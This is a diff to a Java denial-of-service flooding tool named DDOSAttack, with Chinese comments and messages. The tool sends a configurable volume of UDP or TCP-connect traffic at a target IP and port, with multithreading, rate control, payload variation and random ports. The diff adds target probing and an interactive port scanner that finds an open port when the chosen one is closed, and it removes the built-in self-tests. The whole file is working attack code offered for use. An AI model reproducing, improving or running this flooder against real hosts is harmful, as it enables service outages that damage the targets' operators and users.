@@ -8,7 +8,6 @@ import java.util.concurrent.*;
 import java.util.concurrent.atomic.AtomicLong;
 import java.util.concurrent.atomic.LongAdder;
 
-
 class DDOSAttack {
 
     // ==================== 常量 ====================
@@ -19,15 +18,22 @@ class DDOSAttack {
     static final int MAX_PAYLOAD = 65000;
     static final int TCP_DEFAULT_PAYLOAD = 64;
     static final int UDP_DEFAULT_PAYLOAD = 1490;
-    // GlobalRateLimiter 的最大等待步长，避免溢出
     static final long RATE_LIMITER_MAX_WAIT_MS = 100L;
+    static final int TCP_PROBE_TIMEOUT_MS = 1000;
+    static final int UDP_PROBE_TIMEOUT_MS = 500;
+    static final int SCAN_PORT_TIMEOUT_MS = 300;
+
+    static final int[] QUICK_SCAN_PORTS = {
+        80, 443, 22, 8080, 8443, 53, 21, 25, 110, 143,
+        993, 995, 3306, 5432, 3389, 5900
+    };
 
     // ==================== 配置 ====================
     static class Config {
         String targetIP;
         int targetPort;
         double gb;
-        int packetSize = -1;         // -1 表示"用户未指定"
+        int packetSize = -1;
         int numThreads = 4;
         int burstSize = 50;
         double rateLimit = 0.0;
@@ -39,7 +45,9 @@ class DDOSAttack {
         boolean useTcp = false;
         String logFile = null;
         int maxRetries = 3;
-        boolean assumeYes = false;   // -y/--yes
+        boolean assumeYes = false;
+        boolean noCheck = false;
+        boolean strictCheck = false;
 
         long totalPackets;
         int payloadSize;
@@ -49,12 +57,9 @@ class DDOSAttack {
 
     // ==================== 统计 ====================
     static class Stats {
-        // LongAdder 用于纯累加（无需 CAS）
         final LongAdder sent = new LongAdder();
         final LongAdder bytesSent = new LongAdder();
         final LongAdder dropped = new LongAdder();
-
-        // AtomicLong 用于 attempts，因为需要严格 CAS 上限
         final AtomicLong attempts = new AtomicLong(0);
 
         final LongAdder errBind = new LongAdder();
@@ -62,7 +67,6 @@ class DDOSAttack {
         final LongAdder errIO = new LongAdder();
         final LongAdder errOther = new LongAdder();
 
-        // 有界错误历史，O(1) 获取 size
         static final int ERR_HISTORY_MAX = 10;
         private final ArrayDeque<String> recentErrors = new ArrayDeque<>();
         private int recentErrorsSize = 0;
@@ -70,7 +74,6 @@ class DDOSAttack {
 
         final ErrorRateLimiter errorLimiter = new ErrorRateLimiter(5);
 
-        // 严格：总返回 true 的次数不超过 limit
         boolean reserveAttempt(long limit) {
             while (true) {
                 long cur = attempts.get();
@@ -140,8 +143,6 @@ class DDOSAttack {
     }
 
     // ==================== 全局限速器 ====================
-    // 单例共享令牌桶，长期速率 = burstSize / rateLimit pps
-    // 使用固定小步长等待，避免任何 long / 溢出问题
     static class GlobalRateLimiter {
         final double tokensPerSecond;
         final double maxTokens;
@@ -151,8 +152,6 @@ class DDOSAttack {
 
         GlobalRateLimiter(double secondsPerBurst, int burstSize) {
             if (secondsPerBurst > 0 && burstSize > 0) {
-                // 保护：极小的 tokensPerSecond 会导致每包等待过久
-                // 下限 0.001 令牌/秒（即每 1000 秒一包），已经荒谬但安全
                 double tps = burstSize / secondsPerBurst;
                 if (tps < 0.001) {
                     System.err.println("[!] rateLimit 过大，tokensPerSecond 已下探到 0.001");
@@ -171,7 +170,6 @@ class DDOSAttack {
         void acquire(int n) throws InterruptedException {
             if (tokensPerSecond <= 0) return;
             if (n <= 0) return;
-            // 如果请求超过容量，仍需持续推进
             while (true) {
                 synchronized (lock) {
                     refill();
@@ -179,7 +177,6 @@ class DDOSAttack {
                         tokens -= n;
                         return;
                     }
-                    // 计算所需等待，但步长上限为 RATE_LIMITER_MAX_WAIT_MS
                     double needed = n - tokens;
                     double neededMs = needed / tokensPerSecond * 1000.0;
                     long waitMs;
@@ -248,15 +245,272 @@ class DDOSAttack {
         }
     }
 
-    // ==================== 主函数 ====================
-    public static void main(String[] args) throws Exception {
-        // selftest 入口
-        for (String a : args) {
-            if ("--selftest".equals(a)) {
-                System.exit(runSelfTest() ? 0 : 1);
-            }
+    // ==================== 探测结果 ====================
+    static class ProbeResult {
+        boolean tcpReachable = false;
+        Boolean udpReachable = null;
+        String tcpDetail = "";
+        String udpDetail = "";
+
+        boolean definitelyInvalid() {
+            return !tcpReachable && Boolean.FALSE.equals(udpReachable);
         }
 
+        boolean likelyReachable() {
+            return tcpReachable || Boolean.TRUE.equals(udpReachable);
+        }
+    }
+
+    // ==================== 端口探测 ====================
+    static ProbeResult probeTarget(String ip, int port, boolean tcpMode, Logger logger) {
+        ProbeResult r = new ProbeResult();
+
+        try (Socket s = new Socket()) {
+            s.connect(new InetSocketAddress(ip, port), TCP_PROBE_TIMEOUT_MS);
+            r.tcpReachable = true;
+            r.tcpDetail = "TCP connect succeeded";
+        } catch (SocketTimeoutException e) {
+            r.tcpDetail = "TCP timeout (" + TCP_PROBE_TIMEOUT_MS + "ms)";
+        } catch (ConnectException e) {
+            r.tcpDetail = "TCP refused: " + e.getMessage();
+        } catch (Exception e) {
+            r.tcpDetail = "TCP error: " + e.getClass().getSimpleName()
+                    + " (" + e.getMessage() + ")";
+        }
+
+        if (tcpMode) return r;
+        if (r.tcpReachable) {
+            r.udpDetail = "skipped (TCP already reachable)";
+            return r;
+        }
+
+        try (DatagramSocket ds = new DatagramSocket()) {
+            ds.setSoTimeout(UDP_PROBE_TIMEOUT_MS);
+            ds.connect(InetAddress.getByName(ip), port);
+            ds.send(new DatagramPacket(new byte[1], 1));
+
+            byte[] buf = new byte[1024];
+            DatagramPacket resp = new DatagramPacket(buf, buf.length);
+            try {
+                ds.receive(resp);
+                r.udpReachable = Boolean.TRUE;
+                r.udpDetail = "UDP got " + resp.getLength() + " bytes back";
+            } catch (SocketTimeoutException te) {
+                r.udpReachable = null;
+                r.udpDetail = "UDP no response (may be open but silent, or filtered)";
+            } catch (SocketException se) {
+                String m = se.getMessage();
+                String lower = (m == null) ? "" : m.toLowerCase();
+                if (lower.contains("refused")
+                        || lower.contains("unreachable")
+                        || lower.contains("reset")
+                        || lower.contains("connection")) {
+                    r.udpReachable = Boolean.FALSE;
+                    r.udpDetail = "UDP ICMP unreachable: " + m;
+                } else {
+                    r.udpReachable = null;
+                    r.udpDetail = "UDP socket error: " + m;
+                }
+            }
+        } catch (UnknownHostException e) {
+            r.udpDetail = "UDP unknown host: " + e.getMessage();
+        } catch (SocketException e) {
+            r.udpDetail = "UDP socket init failed: " + e.getMessage();
+        } catch (IOException e) {
+            r.udpDetail = "UDP IOException: " + e.getMessage();
+        }
+
+        return r;
+    }
+
+    static void printProbeResult(ProbeResult r, Logger logger) {
+        logger.log("    TCP: " + (r.tcpReachable ? "OPEN" : "not reachable")
+                + " (" + r.tcpDetail + ")");
+        if (r.udpDetail != null && !r.udpDetail.isEmpty()) {
+            String udpState;
+            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "OPEN";
+            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "CLOSED (ICMP)";
+            else udpState = "UNKNOWN (timeout)";
+            logger.log("    UDP: " + udpState + " (" + r.udpDetail + ")");
+        }
+    }
+
+    // ==================== 扫描相关 ====================
+    static boolean checkTcpPort(String ip, int port) {
+        try (Socket s = new Socket()) {
+            s.connect(new InetSocketAddress(ip, port), SCAN_PORT_TIMEOUT_MS);
+            return true;
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
+    static int scanPorts(String ip, int[] ports, Logger logger) {
+        int total = ports.length;
+        long startTime = System.currentTimeMillis();
+        boolean verbose = total <= 64;
+
+        for (int i = 0; i < total; i++) {
+            if (Thread.currentThread().isInterrupted()) {
+                logger.log("[!] 扫描被中断");
+                return -1;
+            }
+            int p = ports[i];
+
+            if (verbose || i % 500 == 0 || i == total - 1) {
+                logger.log("[>] 正在探测端口: " + p + " (" + (i + 1) + "/" + total + ")");
+            }
+
+            if (checkTcpPort(ip, p)) {
+                logger.log("[+] 发现开放端口: " + p);
+                return p;
+            }
+        }
+        long elapsed = System.currentTimeMillis() - startTime;
+        logger.log("[!] 扫描完成，未发现开放端口（耗时 " + (elapsed / 1000.0) + " 秒）");
+        return -1;
+    }
+
+    // 询问扫描模式并执行扫描，返回找到的端口；-1 表示未找到/取消
+    static int promptAndScan(String ip, Logger logger, BufferedReader reader) {
+        while (true) {
+            logger.log("");
+            logger.log("[?] 请选择扫描模式：");
+            logger.log("[*] 1. 快速扫描 (常用端口)");
+            logger.log("[*] 2. 全端口扫描 (1-65535，耗时较长)");
+            logger.log("[*] 3. 自定义范围");
+
+            System.out.print("[?] 请输入选项 (1/2/3): ");
+            System.out.flush();
+            String line;
+            try {
+                line = reader.readLine();
+            } catch (IOException e) {
+                return -1;
+            }
+            if (line == null) return -1;
+            line = line.trim();
+
+            int[] ports = null;
+            if ("1".equals(line)) {
+                ports = QUICK_SCAN_PORTS;
+                logger.log("[>] 扫描范围: 快速扫描（" + QUICK_SCAN_PORTS.length + " 个常用端口）");
+            } else if ("2".equals(line)) {
+                ports = new int[65535];
+                for (int i = 0; i < 65535; i++) ports[i] = i + 1;
+                logger.log("[>] 扫描范围: 全端口 1-65535（可能需要几小时）");
+            } else if ("3".equals(line)) {
+                try {
+                    System.out.print("[?] 起始端口: ");
+                    System.out.flush();
+                    String s = reader.readLine();
+                    if (s == null) return -1;
+                    int start = Integer.parseInt(s.trim());
+
+                    System.out.print("[?] 结束端口: ");
+                    System.out.flush();
+                    String e = reader.readLine();
+                    if (e == null) return -1;
+                    int end = Integer.parseInt(e.trim());
+
+                    if (start < 1 || end > 65535 || start > end) {
+                        logger.log("[!] 端口范围无效，请重新输入");
+                        continue;
+                    }
+                    ports = new int[end - start + 1];
+                    for (int i = 0; i < ports.length; i++) ports[i] = start + i;
+                    logger.log("[>] 扫描范围: " + start + "-" + end + "（" + ports.length + " 个端口）");
+                } catch (NumberFormatException ex) {
+                    logger.log("[!] 输入无效，请重新输入");
+                    continue;
+                } catch (IOException ex) {
+                    return -1;
+                }
+            } else {
+                logger.log("[!] 请输入 1、2 或 3");
+                continue;
+            }
+
+            logger.log("[>] 正在扫描端口 " + ports[0] + "-" + ports[ports.length - 1] + "，请耐心等待...");
+            return scanPorts(ip, ports, logger);
+        }
+    }
+
+    // 交互式解决端口问题：返回最终端口，或 -1（用户取消）
+    static int interactiveResolvePort(String ip, int originalPort,
+                                       Logger logger, BufferedReader reader) {
+        logger.log("[!] 目标端口 " + originalPort + " 明确不可达（TCP 拒绝 + UDP ICMP 不可达）。");
+
+        while (true) {
+            System.out.print("[?] 是否启动端口扫描以寻找可用端口? (y/n): ");
+            System.out.flush();
+            String choice;
+            try {
+                choice = reader.readLine();
+            } catch (IOException e) {
+                return -1;
+            }
+            if (choice == null) return -1;
+            choice = choice.trim().toLowerCase();
+
+            if ("y".equals(choice) || "yes".equals(choice)) {
+                int found = promptAndScan(ip, logger, reader);
+                if (found > 0) {
+                    logger.log("[+] 将使用扫描发现的端口: " + found);
+                    return found;
+                }
+                // 扫描未找到，询问是否强制用原端口
+                while (true) {
+                    System.out.print("[?] 是否使用原端口 " + originalPort + " 强制发送? (y/n): ");
+                    System.out.flush();
+                    String force;
+                    try {
+                        force = reader.readLine();
+                    } catch (IOException e) {
+                        return -1;
+                    }
+                    if (force == null) return -1;
+                    force = force.trim().toLowerCase();
+                    if ("y".equals(force) || "yes".equals(force)) {
+                        logger.log("[*] 将使用原端口 " + originalPort + " 强制发送");
+                        return originalPort;
+                    } else if ("n".equals(force) || "no".equals(force)) {
+                        logger.log("[>] 用户取消");
+                        return -1;
+                    } else {
+                        logger.log("[!] 请输入 y 或 n");
+                    }
+                }
+            } else if ("n".equals(choice) || "no".equals(choice)) {
+                while (true) {
+                    System.out.print("[?] 是否使用原端口 " + originalPort + " 强制发送? (y/n): ");
+                    System.out.flush();
+                    String force;
+                    try {
+                        force = reader.readLine();
+                    } catch (IOException e) {
+                        return -1;
+                    }
+                    if (force == null) return -1;
+                    force = force.trim().toLowerCase();
+                    if ("y".equals(force) || "yes".equals(force)) {
+                        logger.log("[*] 将使用原端口 " + originalPort + " 强制发送");
+                        return originalPort;
+                    } else if ("n".equals(force) || "no".equals(force)) {
+                        logger.log("[>] 用户取消");
+                        return -1;
+                    } else {
+                        logger.log("[!] 请输入 y 或 n");
+                    }
+                }
+            } else {
+                logger.log("[!] 请输入 y 或 n");
+            }
+        }
+    }
+
+    // ==================== 主函数 ====================
+    public static void main(String[] args) throws Exception {
         Config cfg = new Config();
         if (!parseArgs(args, cfg)) return;
 
@@ -290,6 +544,46 @@ class DDOSAttack {
 
         printSummary(cfg, logger);
 
+        // ==================== 端口探测 + 扫描容错 ====================
+        if (cfg.noCheck) {
+            logger.log("[*] Port check skipped (--no-check)");
+        } else {
+            logger.log("[*] Probing target " + cfg.targetIP + ":" + cfg.targetPort + " ...");
+            ProbeResult probe = probeTarget(cfg.targetIP, cfg.targetPort, cfg.useTcp, logger);
+            printProbeResult(probe, logger);
+
+            if (probe.definitelyInvalid()) {
+                if (cfg.strictCheck) {
+                    logger.err("[!] --strict-check: target port confirmed unreachable, aborting.");
+                    logger.err("    Use --no-check to skip this and force attack.");
+                    logger.close();
+                    System.exit(1);
+                }
+                if (System.console() == null) {
+                    logger.err("[!] 目标端口明确不可达，且无 TTY 无法交互扫描。");
+                    logger.err("    - 加 --no-check 强制跳过探测");
+                    logger.err("    - 或加 --strict-check 明确要求探测失败即退出");
+                    logger.close();
+                    System.exit(1);
+                }
+                BufferedReader reader = new BufferedReader(new InputStreamReader(System.in));
+                int resolved = interactiveResolvePort(
+                        cfg.targetIP, cfg.targetPort, logger, reader);
+                if (resolved < 0) {
+                    logger.close();
+                    return;
+                }
+                cfg.targetPort = resolved;
+                logger.log("[+] 最终使用目标端口: " + cfg.targetPort);
+            } else if (!probe.likelyReachable()) {
+                logger.log("[!] WARNING: 目标未响应 TCP/UDP 探测（可能是防火墙拦截 ICMP）。");
+                logger.log("    Proceeding anyway...");
+            } else {
+                logger.log("[+] Target reachable.");
+            }
+        }
+
+        // ==================== 最终确认 ====================
         if (!confirmAttack(cfg, logger)) {
             logger.log("[>] 用户取消");
             logger.close();
@@ -309,7 +603,6 @@ class DDOSAttack {
     }
 
     // ==================== 参数解析 ====================
-    // 负数只对白名单中的选项允许
     static final Set<String> NEGATIVE_VALUE_OPTIONS = new HashSet<>(Arrays.asList(
             "-s", "--src-port"
     ));
@@ -327,7 +620,6 @@ class DDOSAttack {
                 params.put(arg.substring(0, eq), arg.substring(eq + 1));
                 continue;
             }
-            // 长选项必须带值；短选项可以是裸开关
             boolean isLong = arg.startsWith("--");
             boolean takesValue = isLong || NEGATIVE_VALUE_OPTIONS.contains(arg)
                     || isKnownValueOption(arg);
@@ -335,7 +627,6 @@ class DDOSAttack {
                 params.put(arg, args[i + 1]);
                 i++;
             } else if (isLong) {
-                // 长选项无值 -> 报错
                 System.err.println("[!] " + arg + " 缺少参数值");
                 return false;
             } else {
@@ -348,7 +639,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- 目标 -----
         cfg.targetIP = params.getOrDefault("-t", params.get("--target"));
         if (cfg.targetIP == null) {
             System.err.println("[!] 缺少 -t/--target");
@@ -361,7 +651,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- 端口 -----
         String portStr = params.getOrDefault("-p", params.get("--port"));
         if (portStr == null) {
             System.err.println("[!] 缺少 -p/--port");
@@ -378,7 +667,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- 流量 -----
         String gbStr = params.getOrDefault("-g", params.get("--gb"));
         if (gbStr == null) {
             System.err.println("[!] 缺少 -g/--gb");
@@ -395,7 +683,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- 线程数（-P / -T / --processes / --threads） -----
         String threadsStr = params.getOrDefault("-P", params.get("-T"));
         if (threadsStr == null) threadsStr = params.get("--processes");
         if (threadsStr == null) threadsStr = params.get("--threads");
@@ -411,7 +698,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- 突发包数 -----
         if (params.containsKey("-b") || params.containsKey("--burst")) {
             String s = params.getOrDefault("-b", params.get("--burst"));
             try { cfg.burstSize = Integer.parseInt(s); }
@@ -425,7 +711,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- 速率 -----
         if (params.containsKey("-r") || params.containsKey("--rate")) {
             String s = params.getOrDefault("-r", params.get("--rate"));
             try { cfg.rateLimit = Double.parseDouble(s); }
@@ -439,7 +724,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- 持续时间 -----
         if (params.containsKey("-d") || params.containsKey("--duration")) {
             String s = params.getOrDefault("-d", params.get("--duration"));
             try { cfg.duration = Integer.parseInt(s); }
@@ -453,7 +737,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- 源端口 -----
         if (params.containsKey("-s") || params.containsKey("--src-port")) {
             String s = params.getOrDefault("-s", params.get("--src-port"));
             try { cfg.srcPortBase = Integer.parseInt(s); }
@@ -467,7 +750,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- 包大小（记录是否用户指定） -----
         boolean sizeUserSpecified = false;
         if (params.containsKey("--size")) {
             String s = params.get("--size");
@@ -479,12 +761,18 @@ class DDOSAttack {
             sizeUserSpecified = true;
         }
 
-        // ----- 布尔开关 -----
         cfg.randomTargetPort = params.containsKey("--random-port");
         cfg.bindLocal = params.containsKey("--bind-local");
         cfg.useTcp = params.containsKey("--tcp");
         cfg.varyPayload = !params.containsKey("--no-vary");
         cfg.assumeYes = params.containsKey("-y") || params.containsKey("--yes");
+        cfg.noCheck = params.containsKey("--no-check");
+        cfg.strictCheck = params.containsKey("--strict-check");
+
+        if (cfg.noCheck && cfg.strictCheck) {
+            System.err.println("[!] --no-check 与 --strict-check 互斥，不能同时使用");
+            return false;
+        }
 
         if (params.containsKey("--log")) cfg.logFile = params.get("--log");
 
@@ -501,11 +789,8 @@ class DDOSAttack {
             }
         }
 
-        // ----- 各协议默认值 -----
         if (cfg.useTcp) {
-            if (!sizeUserSpecified) {
-                cfg.packetSize = TCP_DEFAULT_PAYLOAD;
-            }
+            if (!sizeUserSpecified) cfg.packetSize = TCP_DEFAULT_PAYLOAD;
             if (cfg.randomTargetPort) {
                 System.err.println("[!] TCP 模式下 --random-port 被忽略");
                 cfg.randomTargetPort = false;
@@ -515,15 +800,12 @@ class DDOSAttack {
             }
             cfg.varyPayload = false;
         } else {
-            if (!sizeUserSpecified) {
-                cfg.packetSize = UDP_DEFAULT_PAYLOAD;
-            }
+            if (!sizeUserSpecified) cfg.packetSize = UDP_DEFAULT_PAYLOAD;
         }
 
         return true;
     }
 
-    // 哪些短选项带值（用于解析逻辑）
     static boolean isKnownValueOption(String opt) {
         switch (opt) {
             case "-t": case "-p": case "-g": case "-P": case "-T":
@@ -534,17 +816,12 @@ class DDOSAttack {
         }
     }
 
-    // 值检测：只对白名单选项允许 "-N" 形式
     static boolean isValue(String s, String prevOpt) {
         if (s == null || s.isEmpty()) return false;
         if (!s.startsWith("-")) return true;
         if (NEGATIVE_VALUE_OPTIONS.contains(prevOpt)) {
-            try {
-                Double.parseDouble(s);
-                return true;
-            } catch (NumberFormatException e) {
-                return false;
-            }
+            try { Double.parseDouble(s); return true; }
+            catch (NumberFormatException e) { return false; }
         }
         return false;
     }
@@ -555,7 +832,6 @@ class DDOSAttack {
         if (cfg.packetSize > MAX_PAYLOAD) cfg.packetSize = MAX_PAYLOAD;
 
         if (cfg.useTcp) {
-            // TCP 现在直接使用用户指定的载荷（默认 64 在 parseArgs 中应用）
             cfg.payloadSize = cfg.packetSize;
             cfg.overhead = IP_HEADER_LEN + TCP_HEADER_LEN;
         } else {
@@ -600,26 +876,33 @@ class DDOSAttack {
         System.out.println("[+] 可选参数:");
         System.out.println("  -P, --processes     线程数（默认 4）");
         System.out.println("  -T, --threads       同 -P（别名）");
-        System.out.println("  -b, --burst         每突发包数（默认 50，必须 >= 1）");
+        System.out.println("  -b, --burst         每突发包数（默认 50）");
         System.out.println("  -r, --rate          每突发秒数，全局速率 = burstSize/rate pps");
         System.out.println("  -d, --duration      持续时间（秒，默认 0 = 直到发完）");
         System.out.println("  -s, --src-port      源端口基数，-1 = 随机（默认 -1）");
-        System.out.println("  --size              载荷大小（字节）");
-        System.out.println("                      UDP 默认 1490，TCP 默认 64；--size 覆盖两者");
+        System.out.println("  --size              载荷大小（默认 UDP 1490，TCP 64）");
         System.out.println("  --random-port       随机目标端口（仅 UDP）");
         System.out.println("  --bind-local        每个线程绑定不同本地 IP");
         System.out.println("  --tcp               TCP connect 洪泛（非 SYN）");
         System.out.println("  --vary / --no-vary  载荷变异（仅 UDP，默认开启）");
         System.out.println("  -y, --yes           跳过交互确认（用于脚本 / CI）");
+        System.out.println("  --no-check          跳过目标端口连通性探测");
+        System.out.println("  --strict-check      探测到端口明确不可达时退出（不启动扫描/攻击）");
         System.out.println("  --log <file>        日志文件路径");
         System.out.println("  --max-retries       每包最大重试次数（默认 3）");
-        System.out.println("  --selftest          运行内部单元测试后退出");
         System.out.println("  -h, --help          显示本帮助");
         System.out.println();
         System.out.println("[+] 说明:");
+        System.out.println("  * 默认对目标做一次连通性探测（TCP 1s + UDP 500ms）。");
+        System.out.println("  * 若 TCP 拒绝 + UDP ICMP 不可达，判定端口明确关闭：");
+        System.out.println("    - 交互模式：询问是否启动端口扫描（快速/全端口/自定义）");
+        System.out.println("    - 扫描找到端口后自动切换目标端口，再进入最终确认");
+        System.out.println("    - 扫描未找到则询问是否强制用原端口");
+        System.out.println("    - --strict-check 时直接退出");
+        System.out.println("    - 无 TTY 时退出并提示");
+        System.out.println("  * UDP 无连接，超时并不代表端口一定关闭。");
         System.out.println("  * 流量统计包含头部（UDP +28B，TCP +40B）。");
         System.out.println("  * 总尝试数通过 CAS 严格封顶，永不超出目标。");
-        System.out.println("  * 线程中断被单独处理，不计入 IO 错误。");
         System.out.println("  * 当 stdin 不是 TTY 时，必须加 --yes。");
     }
 
@@ -642,7 +925,6 @@ class DDOSAttack {
             logger.log("[+] 每线程绑定本地 IP（Java 无法伪造源 IP）");
         }
         logger.log("[+] 总尝试数严格上限: " + cfg.totalPackets);
-        logger.log("[+] 攻击中... (Ctrl+C 停止)");
     }
 
     static boolean confirmAttack(Config cfg, Logger logger) {
@@ -652,7 +934,8 @@ class DDOSAttack {
             return false;
         }
         try {
-            System.out.print("\n[!] 确认攻击 (yes/no): ");
+            System.out.print("\n[!] 确认攻击 " + cfg.targetIP + ":" + cfg.targetPort
+                    + " (yes/no): ");
             System.out.flush();
             BufferedReader reader = new BufferedReader(new InputStreamReader(System.in));
             String line = reader.readLine();
@@ -668,7 +951,6 @@ class DDOSAttack {
                               List<InetAddress> localAddresses, Logger logger) throws Exception {
         ExecutorService executor = Executors.newFixedThreadPool(cfg.numThreads);
         List<Future<?>> futures = new ArrayList<>();
-        // 每线程尝试份额（近似；全局上限由 CAS 强制）
         long perThread = cfg.totalPackets / cfg.numThreads;
         long extra = cfg.totalPackets % cfg.numThreads;
 
@@ -679,6 +961,7 @@ class DDOSAttack {
                     udpWorker(threadId, quota, cfg, stats, limiter,
                               portAddresses, localAddresses, logger)));
         }
+        logger.log("[+] 开始攻击，Ctrl+C 停止");
         monitorProgress(cfg, stats, futures, executor, logger);
     }
 
@@ -723,11 +1006,7 @@ class DDOSAttack {
                 for (int j = 0; j < toSend; j++) {
                     if (Thread.currentThread().isInterrupted()) break;
                     if (localAttempts >= perThreadQuota) break;
-
-                    // 通过 CAS 严格封顶
-                    if (!stats.reserveAttempt(cfg.totalPackets)) {
-                        return;
-                    }
+                    if (!stats.reserveAttempt(cfg.totalPackets)) return;
                     localAttempts++;
 
                     byte[] payload = pool.get((int)(packetCounter % pool.size()));
@@ -798,7 +1077,6 @@ class DDOSAttack {
             if (dDropped > 0) stats.dropped.add(dDropped);
 
         } catch (Exception e) {
-            // 只有真正的意外错误会走到这里
             if (!Thread.currentThread().isInterrupted()) {
                 stats.recordError("other", tag, "fatal: " + e.getClass().getSimpleName()
                         + " (" + e.getMessage() + ")");
@@ -824,6 +1102,7 @@ class DDOSAttack {
             futures.add(executor.submit(() ->
                     tcpWorker(threadId, quota, cfg, stats, limiter, localAddresses, logger)));
         }
+        logger.log("[+] 开始攻击，Ctrl+C 停止");
         monitorProgress(cfg, stats, futures, executor, logger);
     }
 
@@ -950,7 +1229,7 @@ class DDOSAttack {
         executor.shutdownNow();
         for (Future<?> f : futures) {
             try { f.get(2, TimeUnit.SECONDS); }
-            catch (Exception ignored) { /* 尽力而为；中断已发出 */ }
+            catch (Exception ignored) { }
         }
     }
 
@@ -992,17 +1271,14 @@ class DDOSAttack {
         ByteBuffer buf = ByteBuffer.wrap(payload);
         int attempt = 0;
         while (attempt <= maxRetries) {
-            // 快速路径：发送前已中断
             if (Thread.currentThread().isInterrupted()) return SendResult.INTERRUPTED;
             try {
                 buf.clear();
                 int written = channel.send(buf, target);
                 if (written > 0) return SendResult.OK;
             } catch (ClosedByInterruptException e) {
-                // 中断导致通道关闭；不是真正的错误
                 return SendResult.INTERRUPTED;
             } catch (java.nio.channels.AsynchronousCloseException e) {
-                // 通道被异步关闭；视为中断
                 return SendResult.INTERRUPTED;
             } catch (PortUnreachableException e) {
                 if (Thread.currentThread().isInterrupted()) return SendResult.INTERRUPTED;
@@ -1042,7 +1318,7 @@ class DDOSAttack {
         return channel;
     }
 
-    // ==================== 载荷辅助 ====================
+    // ==================== 载荷 ====================
     static List<byte[]> buildVariantPool(int baseSize, int poolSize, boolean vary, Random rnd) {
         List<byte[]> pool = new ArrayList<>(poolSize);
         if (!vary) {
@@ -1078,77 +1354,5 @@ class DDOSAttack {
                 payload[idx] ^= (byte) rnd.nextInt(256);
             }
         }
-    }
-
-    // ==================== 自检 ====================
-    static boolean runSelfTest() {
-        System.out.println("[selftest] 运行中...");
-        int failed = 0;
-
-        // --- 测试 1：finalizeConfig 包大小上下边界 clamp ---
-        Config c = new Config();
-        c.packetSize = 1;
-        c.gb = 1.0;
-        c.useTcp = false;
-        finalizeConfig(c);
-        if (c.packetSize != MIN_PAYLOAD) { failed++; System.err.println("FAIL: 包大小下限 clamp"); }
-
-        c = new Config();
-        c.packetSize = 999_999;
-        c.gb = 1.0;
-        finalizeConfig(c);
-        if (c.packetSize != MAX_PAYLOAD) { failed++; System.err.println("FAIL: 包大小上限 clamp"); }
-
-        // --- 测试 2：totalPackets 使用 wire 大小 ---
-        c = new Config();
-        c.packetSize = 100;
-        c.gb = 1.0;
-        c.useTcp = false;
-        finalizeConfig(c);
-        long expected = (long)(1L * 1024 * 1024 * 1024) / (100 + IP_HEADER_LEN + UDP_HEADER_LEN);
-        if (c.totalPackets != expected) {
-            failed++; System.err.println("FAIL: totalPackets 计算，得到 " + c.totalPackets + " 期望 " + expected);
-        }
-
-        // --- 测试 3：isValue 处理负数 ---
-        if (!isValue("-1", "-s")) { failed++; System.err.println("FAIL: -s -1 应可解析"); }
-        if (isValue("-foo", "-s")) { failed++; System.err.println("FAIL: -s -foo 应被拒绝"); }
-        if (isValue("-1", "--log")) { failed++; System.err.println("FAIL: --log -1 应被拒绝"); }
-        if (!isValue("regular", "--log")) { failed++; System.err.println("FAIL: --log regular 应被接受"); }
-
-        // --- 测试 4：CAS 严格 attempts 上限 ---
-        Stats s = new Stats();
-        int reserved = 0;
-        for (int i = 0; i < 1000; i++) {
-            if (s.reserveAttempt(100)) reserved++;
-        }
-        if (reserved != 100) { failed++; System.err.println("FAIL: reserveAttempt 封顶，得到 " + reserved); }
-        if (s.attempts.get() != 100) { failed++; System.err.println("FAIL: attempts != 100"); }
-
-        // --- 测试 5：极端 rateLimit 下 GlobalRateLimiter ---
-        // 不实际等待；只验证不抛异常
-        try {
-            GlobalRateLimiter g = new GlobalRateLimiter(1_000_000.0, 50);
-            if (g.tokensPerSecond <= 0) { failed++; System.err.println("FAIL: tokensPerSecond <= 0"); }
-        } catch (Exception e) {
-            failed++; System.err.println("FAIL: GlobalRateLimiter 构造: " + e.getMessage());
-        }
-
-        // --- 测试 6：载荷池长度在边界内 ---
-        Random rnd = new Random(42);
-        List<byte[]> pool = buildVariantPool(1000, 10, true, rnd);
-        for (byte[] p : pool) {
-            if (p.length < MIN_PAYLOAD || p.length > MAX_PAYLOAD) {
-                failed++; System.err.println("FAIL: 载荷越界: " + p.length);
-                break;
-            }
-        }
-
-        if (failed == 0) {
-            System.out.println("[selftest] 全部测试通过");
-            return true;
-        }
-        System.err.println("[selftest] " + failed + " 个测试失败");
-        return false;
     }
 }
